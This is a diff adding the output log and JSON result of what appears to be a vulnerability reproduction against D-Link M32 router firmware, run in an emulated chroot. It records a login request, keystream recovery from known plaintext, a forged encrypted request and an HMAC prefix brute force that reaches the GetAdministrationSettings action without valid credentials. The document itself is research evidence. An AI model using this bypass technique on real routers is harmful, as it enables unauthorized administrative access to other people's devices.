@@ -1,0 +1,36 @@
+LOGIN_REQUEST_STATUS status=200 cookie_len=24 challenge_len=40 publickey_len=40
+DEVICE_SETTINGS_STATUS status=200 body_len=7073 api_content_len=129
+KEYSTREAM_STATUS cipher_len=48 known_plain_len=48 iv=3EB340CA90DA63BA2D12589732108911
+DEVICE_FIELDS_STATUS DeviceName='' PresentationURL='https://-0000.local/' CAPTCHA='false'
+FORGED_CONTENT_STATUS action=GetAdministrationSettings len=129 body_len=301
+PREFIX_TRY action=GetAdministrationSettings prefix=0 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=1 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=2 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=3 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=4 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=5 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=6 status=401 body_len=0
+PREFIX_TRY action=GetAdministrationSettings prefix=7 status=200 body_len=534
+PREFIX_HIT action=GetAdministrationSettings prefix=7 status=200 body_len=534
+{
+  "scenario": "m32-auth-logic-sub423160-wireless-router",
+  "function": "sub_423160",
+  "profile": "D-Link M32 A1 1.11B02",
+  "passed": true,
+  "status": "reproduced",
+  "http": 200,
+  "body_len": 534,
+  "result": "OK",
+  "uid_len": 24,
+  "keystream_len": 81,
+  "device_fields": {
+    "DeviceName": "",
+    "PresentationURL": "https://-0000.local/",
+    "CAPTCHA": "false"
+  },
+  "evidence": "mode patched sub_422A80 -> WirelessRouter(0x40); Login request + keystream + HMAC prefix brute got GetAdministrationSettings",
+  "harness": [
+    "M32 mode patch sub_422A80=0x40 (WirelessRouter)"
+  ],
+  "note": "requires M32 rootfs root/chroot; httpd bytes restored on exit"
+}
